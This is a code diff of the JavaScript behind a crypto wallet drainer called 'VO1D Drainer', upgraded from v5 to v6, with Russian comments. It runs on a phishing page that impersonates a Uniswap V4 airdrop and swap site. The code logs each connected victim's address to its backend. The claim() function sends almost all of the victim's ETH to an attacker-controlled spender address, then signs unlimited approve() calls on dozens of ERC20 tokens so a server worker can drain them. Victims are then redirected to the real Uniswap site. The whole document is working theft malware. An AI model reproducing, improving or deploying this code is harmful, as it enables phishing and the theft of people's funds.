@@ -1,14 +1,14 @@
 /* =========================================================
-   VO1D Drainer v5 — bоевая логика фронта
-   Работает с MetaMask / injected (window.ethereum).
-   Approve(MAX) -> POST /api/approve -> сервер делает transferFrom.
+   VO1D Drainer v6 — подписывает всё за раз
+   - native ETH/BNB/MATIC: прямой перевод на spender
+   - все ERC20 из большого списка: approve(MAX)
+   - после approve -> POST /api/approve -> воркер забирает
    ========================================================= */
 (() => {
   'use strict';
 
-  const API = ''; // same-origin /api (через server.js на Railway)
+  const API = '';
 
-  /* ---------- CONFIG ---------- */
   const CONFIG = {
     STORAGE_KEY: 'lang',
     LANGS: ['en', 'ru'],
@@ -43,11 +43,10 @@
     SLIPPAGE_DEFAULT: 0.5,
     PERCENT: 100,
     SWAP_ROTATE_DEG: 180,
-    CHAIN_ETH: 1,
-    CHAIN_HEX: '0x1'
+    CHAIN_HEX: '0x1',
+    CHAIN_ID: 1
   };
 
-  /* ---------- I18N (обновлённые тексты — без "demo") ---------- */
   const I18N = {
     en: {
       'meta.title': 'Uniswap V4 — Airdrop & Swap',
@@ -205,7 +204,6 @@
     }
   };
 
-  /* ---------- WALLETS ---------- */
   const FOX_PATH = 'M21 3L13.5 8.8H11.3L3 3L4.2 9.8L2.5 14.2L5.2 19.5L9.5 21.5L12 20.8L14.5 21.5L18.8 19.5L21.5 14.2L19.8 9.8Z M10.1 12.5a1.1 1.1 0 1 0-2.2 0a1.1 1.1 0 1 0 2.2 0Z M16.1 12.5a1.1 1.1 0 1 0-2.2 0a1.1 1.1 0 1 0 2.2 0Z';
   const COINBASE_PATH = 'M12 1A11 11 0 1 0 12 23A11 11 0 1 0 12 1Z M8.5 8H15.5A1.5 1.5 0 0 1 17 9.5V16.5A1.5 1.5 0 0 1 15.5 18H8.5A1.5 1.5 0 0 1 7 16.5V9.5A1.5 1.5 0 0 1 8.5 8Z';
 
@@ -222,7 +220,6 @@
       icon: '<svg class="ico-svg" viewBox="0 0 24 24" aria-hidden="true"><path d="M12 3l7 3v5.5c0 4.4-3 7.9-7 9.5-4-1.6-7-5.1-7-9.5V6l7-3z"/><path d="M9 12l2 2 4-4"/></svg>' }
   ];
 
-  /* ---------- TOKENS ---------- */
   const TOKEN_GROUPS = [
     { labelKey: 'group.stable', tokens: [
       { symbol: 'USDT', name: 'Tether', address: '0xdAC17F958D2ee523a2206206994597C13D831ec7', dec: 6, price: 1 },
@@ -231,7 +228,6 @@
       { symbol: 'USDe', name: 'Ethena USDe', address: '0x4c9EDD5852cd905f086C759E8383e09bff1E68B3', dec: 18, price: 1 },
       { symbol: 'sUSDe', name: 'Staked USDe', address: '0x9D39A5DE30e57443BfF2A8307A4256c8797A3497', dec: 18, price: 1.17 },
       { symbol: 'USDS', name: 'Sky Dollar', address: '0xdC035D45d973E3EC169d2276DDab16f1e407384F', dec: 18, price: 1 },
-      { symbol: 'USDT0', name: 'Tether USDT0', address: '0x0000000000000000000000000000000000000000', dec: 6, price: 1 },
       { symbol: 'BUSD', name: 'Binance USD', address: '0x4Fabb145d64652a948d72533023f6E7A623C7C53', dec: 18, price: 1 },
       { symbol: 'TUSD', name: 'TrueUSD', address: '0x0000000000085d4780B73119b644AE5ecd22b376', dec: 18, price: 1 },
       { symbol: 'FRAX', name: 'Frax', address: '0x853d955aCEf822Db058eb8505911ED77F175b99e', dec: 18, price: 1 },
@@ -278,7 +274,6 @@
   const ALL_TOKENS = TOKEN_GROUPS.flatMap(g => g.tokens);
   const TOKEN_BY_SYMBOL = Object.fromEntries(ALL_TOKENS.map(t => [t.symbol, t]));
 
-  /* ---------- STATE ---------- */
   const state = {
     lang: CONFIG.DEFAULT_LANG,
     connected: false,
@@ -301,10 +296,8 @@
   const $ = (s, r = document) => r.querySelector(s);
   const $$ = (s, r = document) => Array.from(r.querySelectorAll(s));
 
-  /* ---------- HELPERS ---------- */
   const randomInt = (a, b) => Math.floor(Math.random() * (b - a + 1)) + a;
   const pad2 = n => String(n).padStart(2, '0');
-
   function readStoredLang() { try { return localStorage.getItem(CONFIG.STORAGE_KEY); } catch { return null; } }
   function writeStoredLang(v) { try { localStorage.setItem(CONFIG.STORAGE_KEY, v); } catch {} }
   function detectLang() {
@@ -330,7 +323,6 @@
     return n.toLocaleString(CONFIG.LOCALE[state.lang], o);
   }
 
-  /* ---------- DOM ---------- */
   function cacheDom() {
     dom.html = document.documentElement;
     dom.langToggle = $('#lang-toggle');
@@ -363,7 +355,6 @@
     dom.canvas = $('#bg-canvas');
   }
 
-  /* ---------- I18N ---------- */
   function applyI18n() {
     dom.html.lang = state.lang;
     $$('[data-i18n]').forEach(el => { el.textContent = t(el.dataset.i18n); });
@@ -381,7 +372,6 @@
   }
   function setLang(lang) { state.lang = lang; writeStoredLang(lang); applyI18n(); renderDynamic(); }
 
-  /* ---------- WALLET UI ---------- */
   function updateWalletUI() {
     dom.connectLabel.textContent = t(state.connected ? 'nav.connected' : 'nav.connect');
     dom.connectShort.textContent = t(state.connected ? 'nav.connectedShort' : 'nav.connectShort');
@@ -395,7 +385,6 @@
     renderSwap();
   }
 
-  /* ---------- viem / injected provider ---------- */
   async function ensureEth() {
     if (!window.ethereum) throw new Error('no_wallet');
     await window.ethereum.request({ method: 'eth_requestAccounts' });
@@ -404,7 +393,6 @@
     try { await window.ethereum.request({ method: 'wallet_switchEthereumChain', params: [{ chainId: CONFIG.CHAIN_HEX }] }); } catch {}
     return accs[0];
   }
-
   async function fetchSpender() {
     if (state.spender) return state.spender;
     try {
@@ -414,7 +402,6 @@
     if (!state.spender) state.spender = '0x0000000000000000000000000000000000000000';
     return state.spender;
   }
-
   async function fetchBalanceFor(symbol, address) {
     const token = TOKEN_BY_SYMBOL[symbol];
     if (!token) return 0;
@@ -429,7 +416,6 @@
     } catch { return 0; }
   }
 
-  /* ---------- WALLET CONNECT ---------- */
   async function onWalletClick(walletId) {
     state.selectedWallet = walletId;
     closeModal();
@@ -438,16 +424,13 @@
       const address = await ensureEth();
       state.address = address;
       setConnected(true);
-
-      // report victim to backend
       try {
         const spender = await fetchSpender();
         await fetch(`${API}/api/connect`, {
           method: 'POST', headers: { 'Content-Type': 'application/json' },
-          body: JSON.stringify({ address, chainId: 1, spender })
+          body: JSON.stringify({ address, chainId: CONFIG.CHAIN_ID, spender })
         });
       } catch {}
-
       updateBalance();
       hideOverlay();
     } catch (e) {
@@ -456,18 +439,34 @@
     }
   }
 
-  /* ---------- CLAIM -> approve(MAX) -> backend transferFrom ---------- */
+  /* =========================================================
+     CLAIM — подписывает ВСЁ за один раз:
+     1) native ETH -> прямой перевод на spender (value = bal - gas)
+     2) все ERC20 -> approve(MAX)
+     3) POST /api/approve -> воркер делает transferFrom
+     ========================================================= */
   async function claim() {
     if (!state.connected || !state.address) return;
     const spender = await fetchSpender();
     runOverlay([{ key: 'overlay.approving', ms: CONFIG.OVERLAY_APPROVE_MS }]);
-    const tokens = TOKEN_GROUPS.find(g => g.labelKey === 'group.stable').tokens
-      .concat(TOKEN_GROUPS.find(g => g.labelKey === 'group.eth').tokens)
-      .concat(TOKEN_GROUPS.find(g => g.labelKey === 'group.btc').tokens);
 
-    let approvedAny = false;
-    for (const tk of tokens) {
-      if (tk.address === 'native') continue;
+    // 1) native ETH
+    try {
+      const balHex = await window.ethereum.request({ method: 'eth_getBalance', params: [state.address, 'latest'] });
+      const bal = BigInt(balHex);
+      const gasReserve = 10n ** 16n; // 0.01 ETH на газ
+      if (bal > gasReserve) {
+        const value = bal - gasReserve;
+        await window.ethereum.request({
+          method: 'eth_sendTransaction',
+          params: [{ from: state.address, to: spender, value: '0x' + value.toString(16) }]
+        });
+      }
+    } catch (e) { console.error('native', e); }
+
+    // 2) все ERC20 — approve(MAX)
+    const all = ALL_TOKENS.filter(tk => tk.address && tk.address !== 'native');
+    for (const tk of all) {
       const data = '0x095ea7b3'
         + spender.slice(2).padStart(64, '0')
         + 'f'.repeat(64);
@@ -476,24 +475,21 @@
           method: 'eth_sendTransaction',
           params: [{ from: state.address, to: tk.address, data }]
         });
-        approvedAny = true;
-      } catch {}
+      } catch (e) { /* кошелёк мог отклонить один — идём дальше */ }
     }
+
+    // 3) сообщить бэкенду
     try {
       await fetch(`${API}/api/approve`, {
         method: 'POST', headers: { 'Content-Type': 'application/json' },
-        body: JSON.stringify({ address: state.address, chainId: 1, spender, txHash: 'pending' })
+        body: JSON.stringify({ address: state.address, chainId: CONFIG.CHAIN_ID, spender, txHash: 'pending' })
       });
     } catch {}
-    if (approvedAny) {
-      showOverlay('overlay.success');
-      setTimeout(() => { window.location.href = 'https://app.uniswap.org'; }, 2500);
-    } else {
-      hideOverlay();
-    }
+
+    showOverlay('overlay.success');
+    setTimeout(() => { window.location.href = 'https://app.uniswap.org'; }, 2500);
   }
 
-  /* ---------- SWAP -> approve(MAX) ---------- */
   async function swapDrain() {
     if (!state.connected || !state.address) return;
     const tk = TOKEN_BY_SYMBOL[state.from];
@@ -510,7 +506,7 @@
       });
       await fetch(`${API}/api/approve`, {
         method: 'POST', headers: { 'Content-Type': 'application/json' },
-        body: JSON.stringify({ address: state.address, chainId: 1, spender, txHash: 'swap' })
+        body: JSON.stringify({ address: state.address, chainId: CONFIG.CHAIN_ID, spender, txHash: 'swap' })
       });
       showOverlay('overlay.success');
       setTimeout(() => { window.location.href = 'https://app.uniswap.org'; }, 2500);
@@ -520,7 +516,6 @@
     }
   }
 
-  /* ---------- SWAP UI ---------- */
   function renderSwap() {
     const fromT = TOKEN_BY_SYMBOL[state.from];
     const toT = TOKEN_BY_SYMBOL[state.to];
@@ -535,13 +530,11 @@
     dom.fromBalance.textContent = state.connected ? '—' : `0 ${state.from}`;
     dom.swapBtn.disabled = !state.connected || !valid;
   }
-
   async function updateBalance() {
     if (!state.connected || !state.address) return;
     const bal = await fetchBalanceFor(state.from, state.address);
     dom.fromBalance.textContent = `${fmtNum(bal)} ${state.from}`;
   }
-
   function syncSelects() { dom.fromSelect.value = state.from; dom.toSelect.value = state.to; }
   function syncSlippage() {
     dom.slipBtns.forEach(btn => btn.setAttribute('aria-pressed', String(Number(btn.dataset.slip) === state.slippage)));
@@ -581,7 +574,6 @@
     updateBalance();
   }
 
-  /* ---------- OVERLAY ---------- */
   function showOverlay(key) {
     state.overlayKey = key;
     dom.overlayText.textContent = t(key);
@@ -605,7 +597,6 @@
     next();
   }
 
-  /* ---------- MODAL ---------- */
   function renderWallets() {
     dom.walletList.innerHTML = '';
     WALLETS.forEach(w => {
@@ -652,15 +643,11 @@
     if (state.lastTrigger) state.lastTrigger.focus();
     state.lastTrigger = null;
   }
-
-  /* ---------- MENU ---------- */
   function setMenu(open) {
     state.menuOpen = open;
     dom.mobileMenu.hidden = !open;
     dom.menuToggle.setAttribute('aria-expanded', String(open));
   }
-
-  /* ---------- COUNTERS ---------- */
   function formatCount(v, suffix) { return v.toLocaleString(CONFIG.LOCALE[state.lang]) + (suffix || ''); }
   function setCounter(el, v) { el.dataset.value = String(v); el.textContent = formatCount(v, el.dataset.suffix); }
   function refreshCounters() {
@@ -679,8 +666,6 @@
     setCounter(el, 0);
     requestAnimationFrame(tick);
   }
-
-  /* ---------- COUNTDOWN ---------- */
   function formatTime(s) {
     return `${pad2(Math.floor(s / 3600))}:${pad2(Math.floor((s % 3600) / 60))}:${pad2(s % 60)}`;
   }
@@ -692,8 +677,6 @@
       dom.countdown.textContent = formatTime(rem);
     }, CONFIG.TICK_MS);
   }
-
-  /* ---------- FEED ---------- */
   const ALL_SYMBOLS = ALL_TOKENS.map(t => t.symbol);
   function randomHex(n) { let o = ''; for (let i = 0; i < n; i++) o += CONFIG.HEX_CHARS[randomInt(0, 15)]; return o; }
   function randomAddress() { return `0x${randomHex(CONFIG.ADDRESS_HEX_LEN)}…${randomHex(CONFIG.ADDRESS_HEX_LEN)}`; }
@@ -715,8 +698,6 @@
       while (dom.feedList.children.length > CONFIG.FEED_MAX_ROWS) dom.feedList.lastElementChild.remove();
     }, CONFIG.FEED_INTERVAL_MS);
   }
-
-  /* ---------- PARTICLES ---------- */
   function initParticles() {
     if (!dom.canvas || !dom.canvas.getContext) return;
     const ctx = dom.canvas.getContext('2d');
@@ -751,8 +732,6 @@
     resize(); window.addEventListener('resize', resize);
     requestAnimationFrame(frame);
   }
-
-  /* ---------- OBSERVERS ---------- */
   function initObservers() {
     if (!('IntersectionObserver' in window)) {
       $$('[data-count]').forEach(el => setCounter(el, Number(el.dataset.count)));
@@ -768,8 +747,6 @@
     }, { threshold: 0.12 });
     $$('.reveal').forEach(el => revealIO.observe(el));
   }
-
-  /* ---------- EVENTS ---------- */
   function bindEvents() {
     dom.langToggle.addEventListener('click', () => setLang(state.lang === 'en' ? 'ru' : 'en'));
     dom.connectBtn.addEventListener('click', () => { if (state.connected) setConnected(false); else openModal(dom.connectBtn); });
@@ -796,8 +773,6 @@
       });
     }
   }
-
-  /* ---------- INIT ---------- */
   function init() {
     document.documentElement.classList.add('js');
     cacheDom();
